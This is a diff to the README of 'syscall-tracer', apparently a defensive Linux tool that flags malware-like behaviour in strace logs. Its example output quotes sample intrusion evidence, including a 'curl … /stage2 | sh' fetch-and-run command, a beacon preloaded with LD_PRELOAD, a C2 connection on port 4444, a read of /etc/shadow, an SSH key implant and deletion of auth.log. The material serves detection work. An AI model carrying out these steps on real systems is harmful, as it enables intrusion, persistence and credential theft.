@@ -1,5 +1,9 @@
 # syscall-tracer
 
+[![CI](https://github.com/noahv10fox-byte/syscall-tracer/actions/workflows/ci.yml/badge.svg)](https://github.com/noahv10fox-byte/syscall-tracer/actions/workflows/ci.yml)
+[![License: MIT](https://img.shields.io/badge/license-MIT-blue.svg)](LICENSE)
+[![Python 3.10+](https://img.shields.io/badge/python-3.10%2B-blue.svg)](https://www.python.org/downloads/)
+
 Defensive analysis for Linux syscall traces. Give it an `strace -f -tt -y` log
 (or a simple auditd log) and it tells you which process behaved like malware:
 credential reads, persistence writes, shells, odd outbound connections,
@@ -10,7 +14,7 @@ need a fast, repeatable first pass. It is not an EDR, it does not hook the kerne
 and it does not block anything. It reads a file and reports evidence.
 
 - Python 3.10+, standard library plus PyYAML.
-- 16 declarative YAML rules with argument conditions and time windows.
+- 18 declarative YAML rules with argument conditions and time windows.
 - Sliding-window engine, per-process score, per-thread grouping.
 - Exit code that fits a shell script or CI job.
 - One trace per rule in the test suite, plus clean and multi-behavior traces.
@@ -63,113 +67,103 @@ appear in the report and in the process score.
 
 ## Example
 
-Input: [`examples/suspicious.trace`](examples/suspicious.trace) (9 events, one
-process, two threads; a thread reads `/proc/<pid>/mem` after the main thread
-writes a cron job, changes permissions, connects to port 4444 and deletes a log).
+Two traces are in [`examples/`](examples/): a normal web server and a full
+intrusion. This is the real text output for the intrusion:
 
 ```console
-$ syscall-tracer analyze examples/suspicious.trace
+$ syscall-tracer analyze examples/intrusion.trace
 syscall-tracer 0.2.0
-Trace:   examples/suspicious.trace (strace)
-Events:  9 | processes 1 | threads 2 | rules 16 | span 2023-11-14T23:03:20.050000Z -> 2023-11-14T23:03:20.800000Z
-Findings: 9 (high 6, medium 3, low 0)
+Trace:   examples/intrusion.trace (strace)
+Events:  16 | processes 1 | threads 1 | rules 18 | span 2023-11-14T22:15:00.100000Z -> 2023-11-14T22:15:05.200000Z
+Findings: 11 (high 8, medium 3, low 0)
 
 Findings
-[HIGH  ] ST-001 Sensitive credential read | pid 4242 tid 4242 | 2023-11-14T23:03:20.100000Z
-         paths=/etc/shadow
-         4242  1700003000.100000 openat(AT_FDCWD, "/etc/shadow", O_RDONLY) = 3</etc/shadow>
-
-[HIGH  ] ST-002 Configuration write under /etc | pid 4242 tid 4242 | 2023-11-14T23:03:20.200000Z
-         paths=/etc/cron.d/updater
-         4242  1700003000.200000 openat(AT_FDCWD, "/etc/cron.d/updater", O_WRONLY|O_CREAT, 0644) = 4</etc/cron.d/updater>
-
-[HIGH  ] ST-004 Cron or at job written | pid 4242 tid 4242 | 2023-11-14T23:03:20.200000Z
-         paths=/etc/cron.d/updater
-         4242  1700003000.200000 openat(AT_FDCWD, "/etc/cron.d/updater", O_WRONLY|O_CREAT, 0644) = 4</etc/cron.d/updater>
-
-[MEDIUM] ST-009 SUID or SGID bit set | pid 4242 tid 4242 | 2023-11-14T23:03:20.300000Z
-         paths=/tmp/.k
-         4242  1700003000.300000 chmod("/tmp/.k", 04755) = 0
-
-[MEDIUM] ST-007 Outbound connection to an unusual port | pid 4242 tid 4242 | 2023-11-14T23:03:20.500000Z
-         ports=4444
-         4242  1700003000.500000 connect(5, {sa_family=AF_INET, sin_port=htons(4444), sin_addr=inet_addr("203.0.113.9")}, 16) = 0
-
-[HIGH  ] ST-008 Outbound connection to a known C2 port | pid 4242 tid 4242 | 2023-11-14T23:03:20.500000Z
-         ports=4444
-         4242  1700003000.500000 connect(5, {sa_family=AF_INET, sin_port=htons(4444), sin_addr=inet_addr("203.0.113.9")}, 16) = 0
-
-[HIGH  ] ST-013 Log or shell history deletion | pid 4242 tid 4242 | 2023-11-14T23:03:20.600000Z
-         paths=/var/log/syslog
-         4242  1700003000.600000 unlink("/var/log/syslog") = 0
-
-[MEDIUM] ST-006 Shell spawned with a command | pid 4242 tid 4242 | 2023-11-14T23:03:20.700000Z
+[MEDIUM] ST-006 Shell spawned with a command | pid 7001 tid 7001 | 2023-11-14T22:15:00.100000Z
          paths=/bin/sh
-         4242  1700003000.700000 execve("/bin/sh", ["/bin/sh", "-c", "echo pwned"], 0x7ffd3a1b2c30) = 0
+         7001 1700000100.100000 execve("/bin/sh", ["/bin/sh", "-c", "curl -s http://203.0.113.9/stage2 | sh"], 0x7ffd3a1b2c30) = 0
 
-[HIGH  ] ST-012 Write to another process memory | pid 4242 tid 4243 | 2023-11-14T23:03:20.800000Z
-         paths=/proc/4242/mem
-         4243  1700003000.800000 openat(AT_FDCWD, "/proc/4242/mem", O_RDWR) = 6</proc/4242/mem>
+[HIGH  ] ST-001 Sensitive credential read | pid 7001 tid 7001 | 2023-11-14T22:15:00.200000Z
+         paths=/etc/shadow
+         7001 1700000100.200000 openat(AT_FDCWD, "/etc/shadow", O_RDONLY) = 3</etc/shadow>
+
+[HIGH  ] ST-002 Configuration write under /etc | pid 7001 tid 7001 | 2023-11-14T22:15:01.000000Z
+         paths=/etc/systemd/system/updater.service
+         7001 1700000101.000000 openat(AT_FDCWD, "/etc/systemd/system/updater.service", O_WRONLY|O_CREAT|O_TRUNC, 0644) = 4</etc/systemd/system/updater.service>
+
+[HIGH  ] ST-017 systemd unit file written | pid 7001 tid 7001 | 2023-11-14T22:15:01.000000Z
+         paths=/etc/systemd/system/updater.service
+         7001 1700000101.000000 openat(AT_FDCWD, "/etc/systemd/system/updater.service", O_WRONLY|O_CREAT|O_TRUNC, 0644) = 4</etc/systemd/system/updater.service>
+
+[MEDIUM] ST-009 SUID or SGID bit set | pid 7001 tid 7001 | 2023-11-14T22:15:01.300000Z
+         paths=/tmp/.updater
+         7001 1700000101.300000 chmod("/tmp/.updater", 04755) = 0
+
+[HIGH  ] ST-016 SSH authorized_keys write | pid 7001 tid 7001 | 2023-11-14T22:15:02.000000Z
+         paths=/home/deploy/.ssh/authorized_keys
+         7001 1700000102.000000 openat(AT_FDCWD, "/home/deploy/.ssh/authorized_keys", O_WRONLY|O_APPEND) = 5</home/deploy/.ssh/authorized_keys>
+
+[HIGH  ] ST-014 Service persistence command | pid 7001 tid 7001 | 2023-11-14T22:15:03.000000Z
+         paths=/usr/bin/systemctl
+         7001 1700000103.000000 execve("/usr/bin/systemctl", ["systemctl", "enable", "updater.service"], 0x7ffd3a1b2c30) = 0
+
+[HIGH  ] ST-013 Log or shell history deletion | pid 7001 tid 7001 | 2023-11-14T22:15:04.000000Z
+         paths=/var/log/auth.log
+         7001 1700000104.000000 unlink("/var/log/auth.log") = 0
+
+[HIGH  ] ST-018 LD_PRELOAD in the environment | pid 7001 tid 7001 | 2023-11-14T22:15:05.000000Z
+         paths=/usr/bin/curl
+         7001 1700000105.000000 execve("/usr/bin/curl", ["curl", "http://203.0.113.9/beacon"], ["PATH=/usr/bin", "LD_PRELOAD=/tmp/.hide.so"]) = 0
+
+[MEDIUM] ST-007 Outbound connection to an unusual port | pid 7001 tid 7001 | 2023-11-14T22:15:05.100000Z
+         ports=4444
+         7001 1700000105.100000 connect(3, {sa_family=AF_INET, sin_port=htons(4444), sin_addr=inet_addr("203.0.113.9")}, 16) = 0
+
+[HIGH  ] ST-008 Outbound connection to a known C2 port | pid 7001 tid 7001 | 2023-11-14T22:15:05.100000Z
+         ports=4444
+         7001 1700000105.100000 connect(3, {sa_family=AF_INET, sin_port=htons(4444), sin_addr=inet_addr("203.0.113.9")}, 16) = 0
 
 Process scores
-  pid 4242    score 100/100 [high] findings 9 rules ST-001,ST-002,ST-004,ST-006,ST-007,ST-008,ST-009,ST-012,ST-013
+  pid 7001    score 100/100 [high] findings 11 rules ST-001,ST-002,ST-006,ST-007,ST-008,ST-009,ST-013,ST-014,ST-016,ST-017,ST-018
 ```
 
-`--format json` returns the same data as a document with `summary`,
-`findings` and `processes`:
+`--format json` returns the same data as a document with `summary`, `findings`
+and `processes`. This is the real JSON output for the clean trace:
 
 ```json
 {
   "tool": "syscall-tracer",
-  "trace": "examples/suspicious.trace",
+  "warnings": [],
+  "trace": "examples/clean.trace",
   "format": "strace",
   "summary": {
-    "events": 9,
+    "events": 10,
+    "truncated": false,
     "processes": 1,
-    "threads": 2,
-    "rules_loaded": 16,
-    "findings": 9,
-    "high": 6,
-    "medium": 3,
+    "threads": 1,
+    "rules_loaded": 18,
+    "findings": 0,
+    "high": 0,
+    "medium": 0,
     "low": 0,
-    "max_score": 100,
-    "start": "2023-11-14T23:03:20.050000Z",
-    "end": "2023-11-14T23:03:20.800000Z"
+    "max_score": 0,
+    "start": "2023-11-14T22:16:40.100000Z",
+    "end": "2023-11-14T22:16:42.200000Z"
   },
-  "findings": [
-    {
-      "rule_id": "ST-001",
-      "rule_name": "Sensitive credential read",
-      "severity": "high",
-      "pid": 4242,
-      "tid": 4242,
-      "start": "2023-11-14T23:03:20.100000Z",
-      "end": "2023-11-14T23:03:20.100000Z",
-      "start_seconds": 1700003000.1,
-      "end_seconds": 1700003000.1,
-      "duration_seconds": 0.0,
-      "score": 40,
-      "evidence": [
-        "4242  1700003000.100000 openat(AT_FDCWD, \"/etc/shadow\", O_RDONLY) = 3</etc/shadow>"
-      ],
-      "paths": ["/etc/shadow"]
-    }
-  ],
+  "findings": [],
   "processes": [
     {
-      "pid": 4242,
-      "tids": [4242, 4243],
-      "score": 100,
-      "severity": "high",
-      "findings": 9,
-      "rules": ["ST-001", "ST-002", "ST-004", "ST-006", "ST-007", "ST-008", "ST-009", "ST-012", "ST-013"]
+      "pid": 8000,
+      "tids": [
+        8000
+      ],
+      "score": 0,
+      "severity": "none",
+      "findings": 0,
+      "rules": []
     }
   ]
 }
 ```
-
-The real JSON document has all findings; this excerpt is shortened to keep the
-README readable.
 
 ## Rules
 
@@ -299,6 +293,11 @@ a provoked one, and skips only when strace is not installed.
 run finishes within a time and memory budget. CI runs the four commands on
 Python 3.10, 3.11 and 3.12, on Ubuntu 22.04 and Ubuntu 24.04, plus a real trace
 job on Ubuntu 22.04.
+
+## Topics
+
+`security`, `linux`, `strace`, `auditd`, `dfir`, `malware-analysis`,
+`syscall`, `incident-response`, `threat-detection`, `python`.
 
 ## License
 
